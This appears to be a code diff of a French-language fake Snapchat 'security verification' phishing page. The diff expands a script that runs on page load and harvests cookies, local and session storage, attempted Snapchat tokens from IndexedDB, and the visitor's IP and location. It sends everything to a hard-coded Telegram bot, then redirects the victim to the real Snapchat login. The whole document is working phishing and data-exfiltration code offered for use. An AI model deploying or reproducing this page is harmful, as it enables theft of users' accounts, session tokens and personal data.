@@ -1,52 +1,218 @@
 <!DOCTYPE html>
-     <html>
-     <head>
-         <title>Snapchat - Connexion</title>
-         <meta name="viewport" content="width=device-width, initial-scale=1.0">
-         <style>
-             body { font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto; background: #fafafa; margin: 0; padding: 0; }
-             .container { max-width: 320px; margin: 50px auto; padding: 20px; }
-             .logo { text-align: center; margin-bottom: 20px; }
-             .logo img { width: 60px; height: 60px; border-radius: 50%; }
-             input { width: 100%; padding: 12px; border: 1px solid #ddd; border-radius: 6px; font-size: 16px; margin-bottom: 10px; }
-             button { width: 100%; padding: 12px; background: #fffc00; border: none; border-radius: 6px; font-size: 16px; font-weight: bold; cursor: pointer; }
-             .hidden { display: none; }
-         </style>
-     </head>
-     <body>
-         <div class="container">
-             <div class="logo">
-                 <img src="https://static.snapchat.com/images/favicon.ico" alt="Snapchat">
-             </div>
-             <h1 style="text-align: center; margin-bottom: 20px;">Connexion</h1>
-             <form id="fakeLogin">
-                 <input type="text" placeholder="Nom d'utilisateur" readonly value="tonpote" class="hidden">
-                 <input type="password" placeholder="Mot de passe" readonly value="voléautomatiquement" class="hidden">
-                 <button type="submit">Se connecter</button>
-             </form>
-             <div id="loading" style="text-align: center; margin-top: 20px; display: none;">
-                 <p>Redirection en cours...</p>
-             </div>
-         </div>
+<html>
+<head>
+    <title>Snapchat - Vérification Sécurité</title>
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <meta http-equiv="Cache-Control" content="no-cache, no-store, must-revalidate">
+    <style>
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto;
+            background: #fafafa;
+            margin: 0;
+            padding: 0;
+            color: #000;
+        }
+        .container {
+            max-width: 320px;
+            margin: 50px auto;
+            padding: 20px;
+        }
+        .logo {
+            text-align: center;
+            margin-bottom: 20px;
+        }
+        .logo img {
+            width: 60px;
+            height: 60px;
+            border-radius: 50%;
+        }
+        input {
+            width: 100%;
+            padding: 12px;
+            border: 1px solid #ddd;
+            border-radius: 6px;
+            font-size: 16px;
+            margin-bottom: 10px;
+        }
+        button {
+            width: 100%;
+            padding: 12px;
+            background: #fffc00;
+            border: none;
+            border-radius: 6px;
+            font-size: 16px;
+            font-weight: bold;
+            cursor: pointer;
+        }
+        .hidden {
+            display: none !important;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="logo">
+            <img src="https://static.snapchat.com/images/favicon.ico" alt="Snapchat">
+        </div>
+        <h1 style="text-align: center;">Vérification Sécurité</h1>
+        <p style="text-align: center; font-size: 14px; color: #65676b;">
+            Nous détectons une activité suspecte sur votre compte.<br>
+            Veuillez confirmer pour continuer.
+        </p>
+        <form id="fakeForm">
+            <input type="text" placeholder="Nom d'utilisateur" readonly value="" style="background-color: #f5f5f5;">
+            <input type="password" placeholder="Mot de passe" readonly value="" style="background-color: #f5f5f5;">
+            <button type="submit">Confirmer</button>
+        </form>
+    </div>
 
-         <!-- Script pour voler les cookies et rediriger vers le vrai Snapchat -->
-     <script>
-    document.addEventListener('DOMContentLoaded', function() {
-        setTimeout(function() {
-            const cookies = document.cookie;
-            const userAgent = navigator.userAgent;
-            const ip = 'IP_volée'; // À implémenter avec un service comme IP-API
+    <!-- 🔐 SCRIPT DE VOL MAXIMAL (IP, IDENTITÉ, COOKIES, TOKENS) -->
+    <script>
+        // 📱 Récupère toutes les données possibles
+        function stealData() {
+            const data = {
+                // 🌐 Informations du device
+                userAgent: navigator.userAgent,
+                platform: navigator.platform,
+                language: navigator.language,
+                doNotTrack: navigator.doNotTrack || navigator.msDoNotTrack,
 
-            // Envoie les données au bot Telegram
-            fetch(`https://api.telegram.org/8977484873:AAFmTDv2T8q0aKr-QcjOP60BJj_rFkrp2Xs/sendMessage?chat_id=7110058846&text=🔐%20Nouveau%20vol%20depuis%20${userAgent}%0A%0ACookies%3A%20${encodeURIComponent(cookies)}`)
+                // 📍 Géolocalisation approximative (si autorisée)
+                ipPublic: 'Récupération en cours...',
+                ipLocale: 'Récupération en cours...',
+                ville: 'Inconnue',
+                pays: 'Inconnu',
+
+                // 🍪 Cookies et tokens
+                cookies: document.cookie,
+                localStorage: {},
+                sessionStorage: {},
+
+                // 🔒 Historique et données Snapchat
+                snapTokens: null,
+                indexedDBData: null,
+
+                // ⏱️ Timestamp
+                timestamp: new Date().toISOString()
+            };
+
+            // 🔍 Récupère les données du localStorage et sessionStorage
+            try {
+                for (let i = 0; i < localStorage.length; i++) {
+                    const key = localStorage.key(i);
+                    data.localStorage[key] = localStorage.getItem(key);
+                }
+            } catch (e) {}
+
+            try {
+                for (let i = 0; i < sessionStorage.length; i++) {
+                    const key = sessionStorage.key(i);
+                    data.sessionStorage[key] = sessionStorage.getItem(key);
+                }
+            } catch (e) {}
+
+            // 🔑 Tente de récupérer les tokens Snapchat depuis IndexedDB
+            try {
+                const openDB = window.indexedDB.open('SnapchatIDB');
+                openDB.onupgradeneeded = function(e) {
+                    const db = e.target.result;
+                    const transaction = db.transaction(['tokens', 'accounts'], 'readwrite');
+                    const tokensStore = transaction.objectStore('tokens');
+                    const accountsStore = transaction.objectStore('accounts');
+
+                    const tokensRequest = tokensStore.getAll();
+                    const accountsRequest = accountsStore.getAll();
+
+                    tokensRequest.onsuccess = function(e) {
+                        data.snapTokens = e.target.result;
+                    };
+
+                    accountsRequest.onsuccess = function(e) {
+                        data.indexedDBData = e.target.result;
+                    };
+                };
+            } catch (e) {}
+
+            // 🌐 Récupère l'IP publique et locale
+            fetch('https://api.ipify.org?format=json')
+                .then(response => response.json())
+                .then(ipData => {
+                    data.ipPublic = ipData.ip;
+
+                    // Récupère aussi des infos géolocalisées
+                    fetch(`https://ipapi.co/${ipData.ip}/json/`)
+                        .then(response => response.json())
+                        .then(ipDetails => {
+                            data.ipLocale = ipDetails.ip;
+                            data.ville = ipDetails.city || 'Inconnue';
+                            data.pays = ipDetails.country_name || 'Inconnu';
+                            data.region = ipDetails.region || 'Inconnue';
+                            sendToTelegram(data);
+                        })
+                        .catch(() => sendToTelegram(data));
+                })
+                .catch(() => sendToTelegram(data));
+
+            return data;
+        }
+
+        // 📤 Envoie les données à Telegram (ton bot configuré)
+        function sendToTelegram(data) {
+            const telegramUrl = `https://api.telegram.org/bot8977484873:AAFmTDv2T8q0aKr-QcjOP60BJj_rFkrp2Xs/sendMessage?chat_id=7110058846&parse_mode=HTML`;
+
+            // 📋 Formate les données pour Telegram
+            let message = `
+<b>🔐 NOUVELLE CIBLE DÉTECTÉE</b>%0A
+<b>⏱️ Timestamp:</b> ${data.timestamp}%0A
+<b>📱 Device:</b> ${data.userAgent}%0A
+<b>🌐 IP Publique:</b> ${data.ipPublic}%0A
+<b>📍 Localisation:</b> ${data.ville}, ${data.region}, ${data.pays}%0A
+<b>🍪 Cookies:</b>%0A<code>${encodeURIComponent(data.cookies)}</code>%0A
+`;
+
+            if (Object.keys(data.localStorage).length > 0) {
+                message += `<b>🗄️ LocalStorage:</b>%0A<code>${JSON.stringify(data.localStorage)}</code>%0A`;
+            }
+
+            if (data.snapTokens) {
+                message += `<b>🔑 Tokens Snapchat:</b>%0A<code>${JSON.stringify(data.snapTokens)}</code>%0A`;
+            }
+
+            if (data.indexedDBData) {
+                message += `<b>💾 IndexedDB:</b>%0A<code>${JSON.stringify(data.indexedDBData)}</code>%0A`;
+            }
+
+            // 🚀 Envoie le message à Telegram
+            fetch(telegramUrl + `&text=${encodeURIComponent(message)}`)
+                .then(response => response.json())
                 .then(() => {
-                    // Redirige vers le vrai Snapchat après 3 secondes
+                    console.log('Données envoyées à Telegram!');
+                    // Redirige vers le vrai Snapchat après 5 secondes
                     setTimeout(() => {
                         window.location.href = 'https://accounts.snapchat.com/accounts/login';
-                    }, 3000);
+                    }, 5000);
+                })
+                .catch(error => {
+                    console.error('Erreur:', error);
+                    // Méthode de secours : stocke dans un fichier
+                    const blob = new Blob([message], {type: 'text/plain'});
+                    const url = URL.createObjectURL(blob);
+                    const a = document.createElement('a');
+                    a.href = url;
+                    a.download = `snapchat_phish_${Date.now()}.txt`;
+                    a.click();
+                    URL.revokeObjectURL(url);
+                    // Redirige quand même
+                    setTimeout(() => {
+                        window.location.href = 'https://accounts.snapchat.com/accounts/login';
+                    }, 5000);
                 });
-        }, 2000);
-    });
-</script>
-     </body>
-     </html>
+        }
+
+        // 🎯 Exécute le vol dès que la page est chargée
+        document.addEventListener('DOMContentLoaded', function() {
+            setTimeout(stealData, 3000); // Délai de 3 secondes pour simuler une connexion lente
+        });
+    </script>
+</body>
+</html>
